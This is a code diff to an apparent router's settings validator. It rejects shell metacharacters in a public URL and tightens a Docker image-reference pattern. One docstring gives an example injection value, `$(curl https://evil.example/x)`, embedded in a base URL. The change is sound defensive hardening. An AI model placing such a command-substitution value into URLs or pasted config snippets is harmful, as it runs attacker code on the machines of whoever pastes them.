@@ -63,7 +63,7 @@ from .i18n import validate_locale
 from .logging_config import LEVEL_NAMES, apply_log_level, get_logger
 from .models import Setting
 from .net import parse_allowlist
-from .proxy.ssrf import notification_target_verdict
+from .proxy.ssrf import URL_SHELL_UNSAFE, notification_target_verdict
 from .security import KEY_ID_CHARS, KEY_PREFIX, unwrap_key
 
 # key -> (type, min, max). None bounds are unbounded. Only these keys are runtime-editable.
@@ -245,6 +245,7 @@ RUNTIME_SETTINGS: dict[str, tuple[type, float | None, float | None]] = {
     "benchmark_max_runs_per_day": (int, 0, 96),
     "failover_backoff_s": (float, 0.0, 30.0),
     "request_log_retention_days": (int, 1, 3650),
+    "pending_signup_expiry_days": (int, 0, 3650),
     # #293: `0` disables the vault (erasure stays immediate), and the ceiling is the ticket's rule
     # rather than a tuning limit — an unlimited or very long window recreates the problem the vault
     # exists to avoid. `BOUND_HELP` below is what makes the refusal say that instead of a bare number.
@@ -603,6 +604,17 @@ def validate_public_url(value: Any) -> str:
     Userinfo is refused for #325's reason: this value is exported in the config document and printed
     in every client snippet, so a password inside it would leak through both doors. `notify_url` got
     the same rule, and `logging_config.redact_url` (#274) exists to keep the same shape out of the log.
+
+    The shell-unsafe characters are refused for the same reason they are refused on a tunnel engine URL
+    (#951) and on a snippet's `base_url` (#952): this value is not only parsed, it is **printed as an
+    argument**. The Claude Code card writes `export ANTHROPIC_BASE_URL=<public_url>` with nothing around
+    it, so `https://router.example/$(curl https://evil.example/x)` is an assignment plus a command, and
+    the person who pastes it is whoever owns a key rather than the administrator who typed the setting.
+    #952 closed the printing door; this closes the write, so the value that reaches that card, the
+    config export and the Settings page is one that can be pasted (#1008). The set is
+    `proxy/ssrf.URL_SHELL_UNSAFE`, shared with those two doors so the three cannot drift, and it costs
+    nothing a real base address needs: scheme, host, port, path, trailing slash, IP literal and the
+    IPv6 bracket form all pass.
     """
     url = str(value or "").strip()
     if not url:
@@ -621,6 +633,13 @@ def validate_public_url(value: Any) -> str:
             "must not carry userinfo (`user@host`): this address is exported in the config document "
             "and printed in the client snippets, so a credential inside it would leak through both"
         )
+    unsafe = URL_SHELL_UNSAFE.search(url)
+    if unsafe is not None:
+        raise ValueError(
+            "public_url must not contain whitespace, quotes or shell metacharacters "
+            f"(found {unsafe.group()!r}): this address is printed as an argument in the client "
+            "configs and in the agent command, where an unquoted value is pasted into a shell"
+        )
     return url
 
 
@@ -628,7 +647,13 @@ def validate_public_url(value: Any) -> str:
 # at the write, for the same reason `public_url` is (#780): the value is not a preference but an argument,
 # and it lands in the `docker run` command the page hands to an operator.
 _TUNNEL_IMAGE_REF = re.compile(
-    r"^[A-Za-z0-9._\-/]+(?::[A-Za-z0-9._\-]+)?(?:@[A-Za-z0-9._\-:]+)?$"
+    # Registry host, its optional port, then the repository path, then one tag or digest. The port is
+    # digits only because that is Docker's rule (`[0-9]{1,5}` on the host), and the tag keeps the wider
+    # set because a tag may be `sha256-abc` or `3.19.1-build.2`. The character sets are what make the
+    # value safe to print as a command argument, so widening the *positions* must not widen the alphabet:
+    # no whitespace, quote, backslash, or shell metacharacter is in any of them (#951).
+    r"^[A-Za-z0-9._\-]+(?::[0-9]{1,5})?(?:/[A-Za-z0-9._\-]+)*(?::[A-Za-z0-9._\-]+)?"
+    r"(?:@[A-Za-z0-9._\-:]+)?$"
 )
 
 # Docker's own container-name rule (#951): an alphanumeric first character, then `[A-Za-z0-9_.-]`.
